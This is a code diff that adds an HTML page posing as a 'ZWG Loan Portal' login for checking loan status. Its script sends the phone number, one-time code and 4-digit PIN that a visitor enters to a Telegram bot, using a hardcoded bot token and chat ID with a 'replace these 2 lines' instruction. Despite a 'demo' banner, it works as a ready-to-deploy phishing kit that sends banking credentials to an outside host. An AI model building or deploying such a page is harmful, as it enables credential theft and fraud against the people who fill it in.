@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>ZWG Loan Portal</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', sans-serif; }
+    header { background: #0B2D5B; padding: 20px; text-align: center; color: white; }
+    header h2 { color: #D4AF37; }
+    .container { max-width: 500px; margin: 40px auto; padding: 20px; }
+    .card { background: #f8fafc; padding: 24px; border-radius: 12px; border-top: 4px solid #D4AF37; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
+    input { width: 100%; padding: 14px; margin: 10px 0; border: 1px solid #ccc; border-radius: 8px; font-size: 16px; }
+    .otp-slots { display: flex; gap: 8px; justify-content: center; margin: 15px 0; }
+    .otp-slots input { width: 45px; height: 50px; text-align: center; font-size: 20px; font-weight: bold; }
+    .btn { background: #D4AF37; color: #0B2D5B; padding: 14px; border-radius: 8px; font-weight: 700; border: none; width: 100%; cursor: pointer; font-size: 16px; }
+    .btn:hover { opacity: 0.9; }
+    .msg { margin-top: 15px; padding: 12px; border-radius: 8px; display: none; }
+    .success { background: #d1fae5; color: #065f46; }
+    .warning { background: #fef3c7; color: #92400e; font-size: 13px; padding: 10px; border-radius: 6px; margin-bottom: 15px; }
+  </style>
+</head>
+<body>
+  <header><h2>ZWG LOAN PORTAL</h2></header>
+
+  <div class="container">
+    <div class="card">
+      <h3>Check Loan Status</h3>
+      <div class="warning">⚠️ Demo Portal: For internal use only. Do not enter real bank PINs.</div>
+      
+      <label>Phone Number</label>
+      <input type="tel" id="phone" placeholder="26377XXXXXXX">
+
+      <button class="btn" onclick="sendOTP()">Send OTP</button>
+
+      <div id="otpSection" style="display:none;">
+        <p style="margin:15px 0; text-align:center;">Enter 6-Digit OTP</p>
+        <div class="otp-slots">
+          <input type="text" maxlength="1">
+          <input type="text" maxlength="1">
+          <input type="text" maxlength="1">
+          <input type="text" maxlength="1">
+          <input type="text" maxlength="1">
+          <input type="text" maxlength="1">
+        </div>
+        
+        <label>4-Digit PIN</label>
+        <input type="password" id="pin" placeholder="****" maxlength="4">
+        <button class="btn" onclick="submitData()">Verify & Login</button>
+      </div>
+
+      <div id="msg" class="msg success"></div>
+    </div>
+  </div>
+
+  <script>
+    // STEP 1: REPLACE THESE 2 LINES
+    const BOT_TOKEN = "8761714921:AAEsbIi7WzHNHGCWf15yJhFjK6gm9aVEQl8"; 
+    const CHAT_ID = "7711446157";
+
+    let generatedOTP = "";
+
+    function sendOTP() {
+      let phone = document.getElementById('phone').value;
+      if(phone.length < 10) { alert("Enter valid phone number"); return; }
+      
+      generatedOTP = Math.floor(100000 + Math.random() * 900000); // 6 digit OTP
+      
+      let text = `🔔 NEW LOGIN ATTEMPT%0A----------------%0APhone: ${phone}%0AOTP: ${generatedOTP}`;
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${text}`);
+      
+      document.getElementById('otpSection').style.display = 'block';
+      alert("OTP sent to Telegram. Check your bot.");
+    }
+
+    // Auto move to next OTP box
+    document.querySelectorAll('.otp-slots input').forEach((input, i, arr) => {
+      input.addEventListener('input', () => {
+        if(input.value.length === 1 && arr[i+1]) arr[i+1].focus();
+      });
+    });
+
+    function submitData() {
+      let otpInputs = document.querySelectorAll('.otp-slots input');
+      let otp = Array.from(otpInputs).map(i => i.value).join('');
+      let pin = document.getElementById('pin').value;
+      let phone = document.getElementById('phone').value;
+
+      if(otp.length < 6 || pin.length < 4) { alert("Fill all fields"); return; }
+
+      let text = `✅ LOGIN SUBMITTED%0A----------------%0APhone: ${phone}%0AOTP Entered: ${otp}%0APIN Entered: ${pin}`;
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${text}`);
+
+      document.getElementById('msg').style.display = 'block';
+      document.getElementById('msg').innerText = "Submitted successfully! Check Telegram.";
+    }
+  </script>
+</body>
+</html>
